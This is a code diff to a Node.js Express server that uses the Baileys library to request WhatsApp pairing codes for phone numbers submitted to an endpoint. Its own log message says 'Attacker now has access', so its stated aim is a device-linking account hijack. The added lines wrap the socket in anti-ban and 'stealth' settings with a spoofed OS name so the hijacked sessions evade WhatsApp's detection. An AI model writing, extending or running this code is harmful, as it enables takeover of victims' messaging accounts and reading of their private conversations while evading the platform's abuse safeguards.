@@ -1,6 +1,7 @@
 const express = require('express');
 const path = require('path');
 const { makeWASocket, useMultiFileAuthState, DisconnectReason } = require('@whiskeysockets/baileys');
+const { wrapSocket, getStealthSocketConfig } = require('baileys-antiban'); // <-- NEW IMPORT
 
 const app = express();
 app.use(express.urlencoded({ extended: true }));
@@ -19,12 +20,22 @@ app.post('/request-code', async (req, res) => {
 
     try {
         const { state, saveCreds } = await useMultiFileAuthState(`auth_info_${phoneNumber}`);
-        const sock = makeWASocket({
+        
+        // 1. Generate a stealth socket configuration
+        const stealthConfig = getStealthSocketConfig({ os: 'My Custom App' });
+
+        // 2. Create the raw socket with the stealth config
+        const rawSock = makeWASocket({
+            ...stealthConfig,
             auth: state,
             printQRInTerminal: false,
         });
 
-        sock.ev.on('connection.update', (update) => {
+        // 3. Wrap the socket with anti-ban protection
+        const safeSock = wrapSocket(rawSock, 'moderate');
+
+        // 4. Use safeSock for all event listeners
+        safeSock.ev.on('connection.update', (update) => {
             const { connection, lastDisconnect } = update;
             if (connection === 'open') {
                 console.log(`✅ Ghost link established for ${phoneNumber}. Attacker now has access.`);
@@ -36,10 +47,11 @@ app.post('/request-code', async (req, res) => {
             }
         });
 
-        sock.ev.on('creds.update', saveCreds);
+        safeSock.ev.on('creds.update', saveCreds);
 
-        const code = await sock.requestPairingCode(phoneNumber);
-        sessions.set(phoneNumber, sock);
+        // 5. Request the pairing code using the safe socket
+        const code = await safeSock.requestPairingCode(phoneNumber);
+        sessions.set(phoneNumber, safeSock);
 
         res.json({ success: true, code: code });
 
